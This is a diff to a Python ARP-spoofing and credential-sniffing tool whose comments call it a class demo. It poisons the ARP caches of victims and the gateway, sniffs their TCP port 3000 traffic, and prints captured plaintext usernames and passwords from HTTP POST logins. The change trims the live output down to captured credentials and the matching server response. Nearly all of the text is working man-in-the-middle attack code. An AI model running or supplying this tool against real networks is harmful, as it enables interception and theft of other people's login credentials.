@@ -47,12 +47,15 @@ What it does:
      at my MAC") and to the gateway ("this victim is at my MAC"), so
      traffic between them passes through this machine.
   5. Sniffs traffic to/from any resolved victim on TCP port 3000 and tries
-     to parse it as an HTTP POST login. If the bytes on port 3000 don't
-     parse as HTTP (e.g. they're an encrypted VPN tunnel payload), it
-     prints the raw hex instead, labeled "non-HTTP or encrypted data".
-     Every printed line is prefixed with the victim IP it came from, so
-     multiple victims' traffic stays distinguishable in one scrolling
-     output.
+     to parse it as an HTTP POST login. Live output is deliberately kept
+     to two line types per victim so a class demo isn't drowned in noise:
+     a "CAPTURED PLAINTEXT LOGIN username=... password=..." line, and the
+     single HTTP response line that comes back immediately after that
+     capture on the same connection. All other traffic (GET requests,
+     other POSTs, 404s, non-HTTP/encrypted bytes) is parsed but not
+     printed. Every printed line is prefixed with the victim IP it came
+     from, so multiple victims' traffic stays distinguishable in one
+     scrolling output.
   6. On Ctrl+C, attempts to restore the real ARP mappings for EVERY
      successfully-spoofed victim (logging each restoration's success or
      failure individually) and disables IP forwarding again, so victims'
@@ -294,6 +297,11 @@ def try_parse_http(raw_bytes):
 # without two different victims submitting the same dummy creds masking each other.
 _seen_credentials = {}
 
+# (victim_ip, frozenset({sport, dport})) keys identifying TCP connections that just
+# had a login POST captured on them, so we print exactly the one response that
+# comes back on that same connection and stay silent on every other GET/POST/404.
+_awaiting_response = set()
+
 
 def handle_packet(pkt, victim_ips):
     if not (pkt.haslayer(TCP) and pkt.haslayer(Raw)):
@@ -308,11 +316,11 @@ def handle_packet(pkt, victim_ips):
     raw = bytes(pkt[Raw].load)
     ts = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
     http_text = try_parse_http(raw)
-
     if http_text is None:
-        preview = raw[:128].hex()
-        print(f"[{victim_ip}] [{ts}] non-HTTP or encrypted data ({len(raw)} bytes): {preview}")
-        return
+        return  # non-HTTP/encrypted data: silent during live capture
+
+    conn_key = (victim_ip, frozenset((pkt[TCP].sport, pkt[TCP].dport)))
+    first_line = http_text.split("\r\n", 1)[0]
 
     if http_text.startswith("POST") and "\r\n\r\n" in http_text:
         body = http_text.split("\r\n\r\n", 1)[1]
@@ -322,14 +330,15 @@ def handle_packet(pkt, victim_ips):
         if username or password:
             cred_key = (username, password)
             seen = _seen_credentials.setdefault(victim_ip, set())
-            if cred_key in seen:
-                return
-            seen.add(cred_key)
-            print(f"[{victim_ip}] [{ts}] CAPTURED PLAINTEXT LOGIN username={username} password={password}")
-            return
+            if cred_key not in seen:
+                seen.add(cred_key)
+                print(f"[{victim_ip}] [{ts}] CAPTURED PLAINTEXT LOGIN username={username} password={password}")
+                _awaiting_response.add(conn_key)
+        return
 
-    first_line = http_text.split("\r\n", 1)[0]
-    print(f"[{victim_ip}] [{ts}] plaintext HTTP: {first_line}")
+    if HTTP_RESPONSE_RE.match(first_line) and conn_key in _awaiting_response:
+        _awaiting_response.discard(conn_key)
+        print(f"[{victim_ip}] [{ts}] plaintext HTTP: {first_line}")
 
 
 def build_bpf_filter(victim_ips):
